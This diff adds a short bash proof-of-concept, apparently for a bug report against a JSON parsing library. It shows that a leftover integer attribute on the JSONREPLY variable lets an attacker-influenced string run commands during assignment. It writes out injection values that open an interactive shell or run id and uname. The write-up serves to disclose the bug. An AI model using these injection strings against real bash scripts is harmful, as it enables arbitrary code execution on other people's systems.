@@ -1,0 +1,22 @@
+#!/usr/bin/env bash
+# BUG-02 - the leftover -i attribute makes a later assignment run code (pops a shell)
+# into arithmetic, and arithmetic runs $(...). No shadowing local needed, unlike
+# BUG-01. The precondition here is just: the caller parsed a NUMBER at some
+# point, then later stores an attacker influenced string into JSONREPLY.
+JP=${JP:-./json-parse.bash}
+. "$JP" || exit 1
+
+# a realistic consumer: first it reads a numeric id from JSON ...
+json-parse <<< '7'            # JSONREPLY is now "declare -gi", attribute leaks out
+echo "[*] after parsing a number: $(declare -p JSONREPLY)"
+
+# ... then later it reuses the same variable to hold some other value that the
+# attacker can influence (a label, a name, a second field, etc).
+if [[ $1 == --interactive && -t 0 ]]; then
+	attacker='a[$(bash -i <>/dev/tty >&0 2>&0)]'
+else
+	attacker='a[$(bash -c "echo; echo [+] shell via the leftover -i attribute; id; uname -sm" >&2)]'
+fi
+
+echo "[*] caller does: JSONREPLY=\$attacker   (thinks it is a harmless string)"
+JSONREPLY=$attacker
